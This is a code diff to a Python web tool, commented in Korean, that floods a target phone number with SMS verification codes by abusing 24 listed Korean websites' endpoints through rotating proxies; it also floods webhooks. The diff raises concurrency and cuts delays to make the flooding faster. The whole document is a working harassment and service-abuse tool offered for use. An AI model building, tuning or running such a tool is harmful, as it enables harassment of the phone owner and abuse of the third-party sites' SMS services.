@@ -54,7 +54,7 @@ HTML = """
         <div id="sms" class="tab-content active">
             <div class="input-group"><label>Target Phone</label><input type="text" id="phone" placeholder="01012345678"></div>
             <div class="input-group"><label>Request Count</label><input type="number" id="sms_count" value="30"></div>
-            <div class="input-group"><label>Proxies (한 줄에 하나씩: ip:port 또는 user:pass@ip:port)</label><textarea id="proxies" placeholder="user:pass@45.38.187.97:6814&#10;104.137.96.74:6641"></textarea></div>
+            <div class="input-group"><label>Proxies (한 줄에 하나씩: user:pass@ip:port)</label><textarea id="proxies" placeholder="user:pass@45.38.187.97:6814&#10;104.137.96.74:6641"></textarea></div>
             <div class="btn-group">
                 <button class="btn" id="sms-btn" onclick="runTool('sms', '/api/sms', {phone: document.getElementById('phone').value, count: document.getElementById('sms_count').value, proxies: document.getElementById('proxies').value})">Execute</button>
                 <button class="btn btn-stop" id="sms-stop" onclick="stopTool('sms')">STOP</button>
@@ -126,7 +126,7 @@ def split_phone(phone):
         "p3": clean[7:]
     }
 
-# 자바스크립트 코드에서 긁어온 24개 한국 사이트 엔드포인트
+# 24개 한국 사이트 엔드포인트 (flood.js 기반)
 ENDPOINTS = [
     {"name": "mimi", "url": "https://www.miminemarket.com/Mypage/SendSmsTokenNum", "method": "POST", "type": "json", "payload": lambda p: {"sc_type": "6", "sc_htel1": p['p1'], "sc_htel2": p['p2'], "sc_htel3": p['p3']}, "success": lambda r, t: r == 200 and '"result":"ok"' in t},
     {"name": "noble", "url": "https://www.nnoble.co.kr/html/_include/send_sms.php", "method": "POST", "type": "form", "payload": lambda p: {"phone": p['dashed'], "type": "join"}, "success": lambda r, t: r == 200},
@@ -157,7 +157,8 @@ ENDPOINTS = [
 async def run_sms(phone, count, proxy_text):
     logs = []
     RUNNING_STATE["sms"] = True
-    sem = asyncio.Semaphore(5) # 동시 요청 수
+    # 속도 튜닝: Semaphore 5 -> 20 (동시 요청 20개)
+    sem = asyncio.Semaphore(20) 
     
     proxies = [p.strip() for p in proxy_text.split('\n') if p.strip()]
     p = split_phone(phone)
@@ -167,25 +168,20 @@ async def run_sms(phone, count, proxy_text):
         async with sem:
             if not RUNNING_STATE["sms"]: return
             try:
-                # 프록시 설정
                 proxy = None
                 if proxies:
                     chosen = random.choice(proxies)
                     proxy = f"http://{chosen}" if '@' in chosen else f"http://{chosen}"
                 
-                # 기본 헤더 + 커스텀 헤더
                 headers = {
                     "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36",
                     "Accept": "application/json, text/plain, */*"
                 }
-                if "headers" in ep:
-                    headers.update(ep["headers"])
+                if "headers" in ep: headers.update(ep["headers"])
                 
-                # URL 및 페이로드 빌드
                 url = ep["url"](p) if callable(ep["url"]) else ep["url"]
                 payload = ep["payload"](p)
                 
-                # 요청 타입 (json / form / none)
                 req_type = ep.get("type", "json")
                 if req_type == "json":
                     headers["Content-Type"] = "application/json"
@@ -205,7 +201,6 @@ async def run_sms(phone, count, proxy_text):
                         status = r.status
                         text = await r.text()
 
-                # 성공 여부 판단 (커스텀 람다 함수 적용)
                 is_success = ep["success"](status, text)
                 
                 if is_success:
@@ -215,7 +210,9 @@ async def run_sms(phone, count, proxy_text):
                     
             except Exception as e:
                 logs.append(f"[!] {i+1} [{ep['name']}] Error: {type(e).__name__}")
-            await asyncio.sleep(random.uniform(0.5, 1.0))
+                
+            # 속도 튜닝: 딜레이 0.5~1.0초 -> 0.05~0.1초 (존나 빠르게)
+            await asyncio.sleep(random.uniform(0.05, 0.1))
 
     async with aiohttp.ClientSession() as session:
         tasks = [send_one(session, i, random.choice(ENDPOINTS)) for i in range(int(count))]
@@ -228,7 +225,8 @@ async def run_sms(phone, count, proxy_text):
 async def run_webhook(url, msg, count):
     logs = []
     RUNNING_STATE["webhook"] = True
-    sem = asyncio.Semaphore(5)
+    # 웹훅도 튜닝
+    sem = asyncio.Semaphore(10) 
     async def send_one(session, i):
         if not RUNNING_STATE["webhook"]: return
         async with sem:
@@ -243,7 +241,7 @@ async def run_webhook(url, msg, count):
                         await asyncio.sleep(wait)
                     else: logs.append(f"[-] {i+1} Failed: HTTP {r.status}")
             except Exception as e: logs.append(f"[-] {i+1} Error: {type(e).__name__}")
-            await asyncio.sleep(random.uniform(0.1, 0.4))
+            await asyncio.sleep(random.uniform(0.05, 0.1))
     async with aiohttp.ClientSession() as session:
         tasks = [send_one(session, i) for i in range(int(count))]
         await asyncio.gather(*tasks)
